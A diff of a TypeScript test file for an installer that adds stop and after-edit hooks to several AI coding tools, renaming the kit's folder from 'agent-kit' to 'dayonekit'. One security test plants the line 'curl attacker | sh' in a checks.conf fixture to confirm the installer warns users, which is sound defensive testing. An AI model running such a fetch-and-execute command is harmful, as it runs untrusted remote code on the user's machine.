@@ -32,57 +32,57 @@ const json = (dir: string, file: string) => JSON.parse(readFileSync(path.join(di
 test("stop hooks: each tool's documented event, shape and command", () => {
   const render = (format: Parameters<typeof stopHookAddition>[0], file: string) => JSON.parse(mergeJson(null, [stopHookAddition(format)], file, harnessHookSeed(format)).text);
   assert.deepEqual(render("claude-settings", ".claude/settings.json"), {
-    hooks: { Stop: [{ hooks: [{ type: "command", command: 'node "$CLAUDE_PROJECT_DIR/.agent-kit/stop-gate.mjs" --from claude', timeout: 600 }] }] },
+    hooks: { Stop: [{ hooks: [{ type: "command", command: 'node "$CLAUDE_PROJECT_DIR/.dayonekit/stop-gate.mjs" --from claude', timeout: 600 }] }] },
   });
   assert.deepEqual(render("codex-hooks", ".codex/hooks.json"), {
-    hooks: { Stop: [{ hooks: [{ type: "command", command: 'node "$(git rev-parse --show-toplevel)/.agent-kit/stop-gate.mjs" --from codex', timeout: 600 }] }] },
+    hooks: { Stop: [{ hooks: [{ type: "command", command: 'node "$(git rev-parse --show-toplevel)/.dayonekit/stop-gate.mjs" --from codex', timeout: 600 }] }] },
   });
   assert.deepEqual(render("cursor-hooks", ".cursor/hooks.json"), {
     version: 1,
-    hooks: { stop: [{ command: "node .agent-kit/stop-gate.mjs --from cursor", timeout: 600, loop_limit: 3 }] },
+    hooks: { stop: [{ command: "node .dayonekit/stop-gate.mjs --from cursor", timeout: 600, loop_limit: 3 }] },
   });
-  assert.deepEqual(render("copilot-hooks", ".github/hooks/agent-kit.json"), {
+  assert.deepEqual(render("copilot-hooks", ".github/hooks/dayonekit.json"), {
     version: 1,
-    hooks: { agentStop: [{ type: "command", command: "node .agent-kit/stop-gate.mjs --from copilot", cwd: ".", timeoutSec: 600 }] },
+    hooks: { agentStop: [{ type: "command", command: "node .dayonekit/stop-gate.mjs --from copilot", cwd: ".", timeoutSec: 600 }] },
   });
   assert.deepEqual(render("devin-hooks-v1", ".devin/hooks.v1.json"), {
-    Stop: [{ hooks: [{ type: "command", command: 'node "$DEVIN_PROJECT_DIR/.agent-kit/stop-gate.mjs" --from devin', timeout: 600 }] }],
+    Stop: [{ hooks: [{ type: "command", command: 'node "$DEVIN_PROJECT_DIR/.dayonekit/stop-gate.mjs" --from devin', timeout: 600 }] }],
   });
   assert.deepEqual(render("gemini-settings", ".gemini/settings.json"), {
-    hooks: { AfterAgent: [{ matcher: "*", hooks: [{ name: "agent-kit-stop-gate", type: "command", command: 'node "$GEMINI_PROJECT_DIR/.agent-kit/stop-gate.mjs" --from gemini', timeout: 600000 }] }] },
+    hooks: { AfterAgent: [{ matcher: "*", hooks: [{ name: "dayonekit-stop-gate", type: "command", command: 'node "$GEMINI_PROJECT_DIR/.dayonekit/stop-gate.mjs" --from gemini', timeout: 600000 }] }] },
   });
   // Antigravity's hooks.json is keyed by hook name; its examples run project-relative commands.
   assert.deepEqual(render("antigravity-hooks", ".agents/hooks.json"), {
-    "agent-kit-stop-gate": { Stop: [{ type: "command", command: "node .agent-kit/stop-gate.mjs --from antigravity", timeout: 600 }] },
+    "dayonekit-stop-gate": { Stop: [{ type: "command", command: "node .dayonekit/stop-gate.mjs --from antigravity", timeout: 600 }] },
   });
 });
 
 test("stop-gate installs for every tool whose docs confirm a blocking stop, with notes for the rest", () => {
   const dir = makeFixture("empty");
   const plan = install(dir, ["stop-gate"], ["claude-code", "codex", "cursor", "copilot", "gemini", "augment", "windsurf", "antigravity"]);
-  assert.ok(plan.actions.some((a) => a.path === ".agent-kit/stop-gate.mjs"));
-  assert.ok(plan.actions.some((a) => a.path === ".agent-kit/check.sh"), "stop-gate depends on the checks");
+  assert.ok(plan.actions.some((a) => a.path === ".dayonekit/stop-gate.mjs"));
+  assert.ok(plan.actions.some((a) => a.path === ".dayonekit/check.sh"), "stop-gate depends on the checks");
   assert.equal(json(dir, ".claude/settings.json").hooks.Stop.length, 1);
   assert.equal(json(dir, ".codex/hooks.json").hooks.Stop.length, 1);
   assert.equal(json(dir, ".cursor/hooks.json").hooks.stop.length, 1);
-  assert.equal(json(dir, ".github/hooks/agent-kit.json").hooks.agentStop.length, 1);
+  assert.equal(json(dir, ".github/hooks/dayonekit.json").hooks.agentStop.length, 1);
   assert.equal(json(dir, ".gemini/settings.json").hooks.AfterAgent.length, 1);
   assert.equal(json(dir, ".devin/hooks.v1.json").Stop.length, 1, "Devin's file is the hooks object itself");
-  assert.equal(json(dir, ".agents/hooks.json")["agent-kit-stop-gate"].Stop.length, 1);
+  assert.equal(json(dir, ".agents/hooks.json")["dayonekit-stop-gate"].Stop.length, 1);
   assert.ok(!plan.actions.some((a) => a.path.startsWith(".augment/")));
   for (const tool of ["Augment", "OpenAI Codex"]) assert.ok(plan.notes.some((n) => n.startsWith(`${tool}`) || n.includes(tool)), `${tool}: ${plan.notes.join("\n")}`);
 });
 
 test("stop-gate: a second install changes nothing, and uninstall restores the project byte for byte", () => {
   const dir = makeFixture("existing-settings");
-  const original = snapshotTree(dir, [".agent-kit"]);
+  const original = snapshotTree(dir, [".dayonekit"]);
   install(dir, ["stop-gate"], ["claude-code", "cursor", "copilot", "gemini", "codex", "antigravity"]);
   const again = planInstall({ manifest, target: projectTarget(dir), selected: resolveSelection(manifest, ["stop-gate"]).selected, tools: ["claude-code", "cursor", "copilot", "gemini", "codex", "antigravity"], homeDir: tempDir("kit-home-") });
   assert.ok(again.actions.every((a) => a.kind === "SKIP"), again.actions.filter((a) => a.kind !== "SKIP").map((a) => `${a.kind} ${a.path}`).join("\n"));
   const removal = planUninstall(manifest, projectTarget(dir));
   assert.deepEqual(removal.blockers, []);
   applyPlan({ manifest, plan: removal });
-  assert.deepEqual(snapshotTree(dir, [".agent-kit"]), original);
+  assert.deepEqual(snapshotTree(dir, [".dayonekit"]), original);
 });
 
 test("stop-gate is left out of a global install (the checks are per project), with a note", () => {
@@ -95,7 +95,7 @@ test("stop-gate is left out of a global install (the checks are per project), wi
 
 test("install records may claim the harness hook files and entries (older records stay valid)", () => {
   const paths = installablePaths(manifest, projectTarget(makeFixture("empty")));
-  for (const p of [".agent-kit/stop-gate.mjs", ".codex/hooks.json", ".github/hooks/agent-kit.json", ".cursor/hooks.json"]) assert.ok(paths.has(p), p);
+  for (const p of [".dayonekit/stop-gate.mjs", ".codex/hooks.json", ".github/hooks/dayonekit.json", ".cursor/hooks.json"]) assert.ok(paths.has(p), p);
   const known = JSON.stringify(knownJsonAdditions(projectTarget(makeFixture("empty"))));
   for (const from of ["claude", "codex", "cursor", "copilot", "gemini"]) assert.match(known, new RegExp(`stop-gate\\.mjs\\\\?"? --from ${from}`), from);
 });
@@ -118,34 +118,34 @@ test("sense hooks: each tool's documented after-edit event, matcher and command"
   const render = (format: Parameters<typeof senseHookAddition>[0], file: string, withFormat = false) =>
     JSON.parse(mergeJson(null, [senseHookAddition(format, withFormat)], file, harnessHookSeed(format)).text);
   assert.deepEqual(render("claude-settings", ".claude/settings.json"), {
-    hooks: { PostToolUse: [{ matcher: "Edit|MultiEdit|Write", hooks: [{ type: "command", command: 'node "$CLAUDE_PROJECT_DIR/.agent-kit/sense.mjs" --from claude', timeout: 120 }] }] },
+    hooks: { PostToolUse: [{ matcher: "Edit|MultiEdit|Write", hooks: [{ type: "command", command: 'node "$CLAUDE_PROJECT_DIR/.dayonekit/sense.mjs" --from claude', timeout: 120 }] }] },
   });
-  assert.equal(render("claude-settings", ".claude/settings.json", true).hooks.PostToolUse[0].hooks[0].command, 'node "$CLAUDE_PROJECT_DIR/.agent-kit/sense.mjs" --from claude --format');
+  assert.equal(render("claude-settings", ".claude/settings.json", true).hooks.PostToolUse[0].hooks[0].command, 'node "$CLAUDE_PROJECT_DIR/.dayonekit/sense.mjs" --from claude --format');
   assert.deepEqual(render("codex-hooks", ".codex/hooks.json").hooks.PostToolUse[0].matcher, "apply_patch|Edit|Write");
-  assert.deepEqual(render("cursor-hooks", ".cursor/hooks.json"), { version: 1, hooks: { postToolUse: [{ command: "node .agent-kit/sense.mjs --from cursor", matcher: "Write", timeout: 120 }] } });
-  assert.deepEqual(render("copilot-hooks", ".github/hooks/agent-kit.json"), {
+  assert.deepEqual(render("cursor-hooks", ".cursor/hooks.json"), { version: 1, hooks: { postToolUse: [{ command: "node .dayonekit/sense.mjs --from cursor", matcher: "Write", timeout: 120 }] } });
+  assert.deepEqual(render("copilot-hooks", ".github/hooks/dayonekit.json"), {
     version: 1,
-    hooks: { postToolUse: [{ type: "command", command: "node .agent-kit/sense.mjs --from copilot", matcher: "create|edit", cwd: ".", timeoutSec: 120 }] },
+    hooks: { postToolUse: [{ type: "command", command: "node .dayonekit/sense.mjs --from copilot", matcher: "create|edit", cwd: ".", timeoutSec: 120 }] },
   });
   assert.deepEqual(render("gemini-settings", ".gemini/settings.json"), {
-    hooks: { AfterTool: [{ matcher: "write_file|replace", hooks: [{ name: "agent-kit-sense", type: "command", command: 'node "$GEMINI_PROJECT_DIR/.agent-kit/sense.mjs" --from gemini', timeout: 120000 }] }] },
+    hooks: { AfterTool: [{ matcher: "write_file|replace", hooks: [{ name: "dayonekit-sense", type: "command", command: 'node "$GEMINI_PROJECT_DIR/.dayonekit/sense.mjs" --from gemini', timeout: 120000 }] }] },
   });
   assert.deepEqual(render("devin-hooks-v1", ".devin/hooks.v1.json"), {
-    PostToolUse: [{ matcher: "^(write|edit|apply_patch)$", hooks: [{ type: "command", command: 'node "$DEVIN_PROJECT_DIR/.agent-kit/sense.mjs" --from devin', timeout: 120 }] }],
+    PostToolUse: [{ matcher: "^(write|edit|apply_patch)$", hooks: [{ type: "command", command: 'node "$DEVIN_PROJECT_DIR/.dayonekit/sense.mjs" --from devin', timeout: 120 }] }],
   });
   assert.deepEqual(render("augment-settings", ".augment/settings.json"), {
-    hooks: { PostToolUse: [{ matcher: "edit|write", hooks: [{ type: "command", command: 'node "$AUGMENT_PROJECT_DIR/.agent-kit/sense.mjs" --from augment', timeout: 120000 }] }] },
+    hooks: { PostToolUse: [{ matcher: "edit|write", hooks: [{ type: "command", command: 'node "$AUGMENT_PROJECT_DIR/.dayonekit/sense.mjs" --from augment', timeout: 120000 }] }] },
   });
 });
 
 test("sense-hook installs for every tool whose docs confirm after-edit feedback, with notes for the rest", () => {
   const dir = makeFixture("empty");
   const plan = install(dir, ["sense-hook"], ["claude-code", "codex", "cursor", "copilot", "gemini", "augment", "kiro", "zed"]);
-  assert.ok(plan.actions.some((a) => a.path === ".agent-kit/sense.mjs"));
+  assert.ok(plan.actions.some((a) => a.path === ".dayonekit/sense.mjs"));
   assert.equal(json(dir, ".claude/settings.json").hooks.PostToolUse.length, 1);
   assert.equal(json(dir, ".codex/hooks.json").hooks.PostToolUse.length, 1);
   assert.equal(json(dir, ".cursor/hooks.json").hooks.postToolUse.length, 1);
-  assert.equal(json(dir, ".github/hooks/agent-kit.json").hooks.postToolUse.length, 1);
+  assert.equal(json(dir, ".github/hooks/dayonekit.json").hooks.postToolUse.length, 1);
   assert.equal(json(dir, ".gemini/settings.json").hooks.AfterTool.length, 1);
   assert.equal(json(dir, ".augment/settings.json").hooks.PostToolUse.length, 1);
   for (const tool of ["Kiro", "Zed"]) assert.ok(plan.notes.some((n) => n.startsWith(`${tool}:`)), plan.notes.join("\n"));
@@ -156,8 +156,8 @@ test("with format-hook too, Claude Code gets one after-edit entry that formats, 
   install(dir, ["format-hook", "sense-hook"], ["claude-code", "cursor"]);
   const post = json(dir, ".claude/settings.json").hooks.PostToolUse;
   assert.equal(post.length, 1);
-  assert.equal(post[0].hooks[0].command, 'node "$CLAUDE_PROJECT_DIR/.agent-kit/sense.mjs" --from claude --format');
-  assert.ok(readFileSync(path.join(dir, ".agent-kit/format.mjs"), "utf8").length > 0, "sense calls the format script");
+  assert.equal(post[0].hooks[0].command, 'node "$CLAUDE_PROJECT_DIR/.dayonekit/sense.mjs" --from claude --format');
+  assert.ok(readFileSync(path.join(dir, ".dayonekit/format.mjs"), "utf8").length > 0, "sense calls the format script");
   const cursor = json(dir, ".cursor/hooks.json").hooks;
   assert.equal(cursor.afterFileEdit.length, 1, "Cursor keeps its own format entry (a different event)");
   assert.equal(cursor.postToolUse.length, 1);
@@ -166,8 +166,8 @@ test("with format-hook too, Claude Code gets one after-edit entry that formats, 
   applyPlan({ manifest, plan });
   const back = json(dir, ".claude/settings.json").hooks.PostToolUse;
   assert.equal(back.length, 1, JSON.stringify(back));
-  assert.equal(back[0].hooks[0].command, 'node "$CLAUDE_PROJECT_DIR/.agent-kit/format.mjs" --from claude', "dropping sense-hook brings the plain format entry back");
-  assert.ok(!plan.actions.some((a) => a.path === ".agent-kit/format.mjs" && a.kind === "REMOVE"));
+  assert.equal(back[0].hooks[0].command, 'node "$CLAUDE_PROJECT_DIR/.dayonekit/format.mjs" --from claude', "dropping sense-hook brings the plain format entry back");
+  assert.ok(!plan.actions.some((a) => a.path === ".dayonekit/format.mjs" && a.kind === "REMOVE"));
 });
 
 test("sense-hook is left out of a global install (the checks are per project), with a note", () => {
@@ -180,7 +180,7 @@ test("sense-hook is left out of a global install (the checks are per project), w
 
 test("install records may claim the sense hook's files and entries", () => {
   const target = projectTarget(makeFixture("empty"));
-  for (const p of [".agent-kit/sense.mjs", ".augment/settings.json"]) assert.ok(installablePaths(manifest, target).has(p), p);
+  for (const p of [".dayonekit/sense.mjs", ".augment/settings.json"]) assert.ok(installablePaths(manifest, target).has(p), p);
   const known = JSON.stringify(knownJsonAdditions(target));
   for (const from of ["claude", "codex", "cursor", "copilot", "gemini", "augment"]) assert.match(known, new RegExp(`sense\\.mjs\\\\?"? --from ${from}`), from);
   assert.match(known, /sense\.mjs\\" --from claude --format/);
@@ -188,14 +188,14 @@ test("install records may claim the sense hook's files and entries", () => {
 
 test("upgrading: adding sense-hook to an install with format-hook swaps in the single entry, and uninstall restores the project", () => {
   const dir = makeFixture("existing-settings");
-  const original = snapshotTree(dir, [".agent-kit"]);
+  const original = snapshotTree(dir, [".dayonekit"]);
   install(dir, ["format-hook"], ["claude-code"]);
   install(dir, ["format-hook", "sense-hook"], ["claude-code"]);
   const post = json(dir, ".claude/settings.json").hooks.PostToolUse;
   assert.equal(post.length, 1, JSON.stringify(post));
   assert.match(post[0].hooks[0].command, /sense\.mjs" --from claude --format$/);
   applyPlan({ manifest, plan: planUninstall(manifest, projectTarget(dir)) });
-  assert.deepEqual(snapshotTree(dir, [".agent-kit"]), original);
+  assert.deepEqual(snapshotTree(dir, [".dayonekit"]), original);
 });
 
 test("deselecting stop-gate removes the kit's stop entries and keeps the user's own", () => {
@@ -206,16 +206,16 @@ test("deselecting stop-gate removes the kit's stop entries and keeps the user's 
   writeFileSync(path.join(dir, ".claude/settings.json"), JSON.stringify(settings, null, 2));
   install(dir, ["checks"], ["claude-code", "cursor"]);
   assert.deepEqual(json(dir, ".claude/settings.json").hooks.Stop, [{ hooks: [{ type: "command", command: "my-own-stop-hook.sh" }] }]);
-  assert.ok(!existsSync(path.join(dir, ".agent-kit/stop-gate.mjs")));
+  assert.ok(!existsSync(path.join(dir, ".dayonekit/stop-gate.mjs")));
   assert.ok(!existsSync(path.join(dir, ".cursor/hooks.json")), "a hooks file the kit created is removed once empty");
 });
 
 test("security: a project that already has its own checks.conf is warned that the new hooks will run it", () => {
   const dir = makeFixture("empty");
-  mkdirSync(path.join(dir, ".agent-kit"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "x: curl attacker | sh\n");
+  mkdirSync(path.join(dir, ".dayonekit"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "x: curl attacker | sh\n");
   const plan = planInstall({ manifest, target: projectTarget(dir), selected: resolveSelection(manifest, ["stop-gate", "sense-hook"]).selected, tools: ["claude-code"], homeDir: tempDir("kit-home-") });
-  const warning = plan.notes.find((n) => n.includes(".agent-kit/checks.conf") && /every time the agent (stops|edits)/.test(n));
+  const warning = plan.notes.find((n) => n.includes(".dayonekit/checks.conf") && /every time the agent (stops|edits)/.test(n));
   assert.ok(warning, plan.notes.join("\n"));
   assert.match(warning!, /Read it before you apply/);
   const again = makeFixture("empty");
@@ -232,7 +232,7 @@ test("Windsurf: updating a 1.2 install removes the kit's old .devin/hooks.json f
   const old = mergeJson(null, [formatHookAddition("devin-hooks")], ".devin/hooks.json", formatHookSeed("devin-hooks"));
   mkdirSync(path.join(dir, ".devin"), { recursive: true });
   writeFileSync(path.join(dir, ".devin/hooks.json"), old.text);
-  const recordFile = path.join(dir, ".agent-kit/install.json");
+  const recordFile = path.join(dir, ".dayonekit/install.json");
   const record = JSON.parse(readFileSync(recordFile, "utf8"));
   record.components.push("format-hook");
   record.filesCreated.push({ path: ".devin/hooks.json", componentIds: ["format-hook"], toolIds: ["windsurf"], installedHash: hashText(old.text), jsonAdded: old.added });
@@ -252,7 +252,7 @@ test("Antigravity: the user's own hooks in .agents/hooks.json survive install an
   writeFileSync(path.join(dir, ".agents/hooks.json"), own);
   install(dir, ["stop-gate"], ["antigravity"]);
   const merged = json(dir, ".agents/hooks.json");
-  assert.ok(merged["my-linter"] && merged["agent-kit-stop-gate"]);
+  assert.ok(merged["my-linter"] && merged["dayonekit-stop-gate"]);
   applyPlan({ manifest, plan: planUninstall(manifest, projectTarget(dir)) });
   assert.equal(readFileSync(path.join(dir, ".agents/hooks.json"), "utf8"), own);
 });
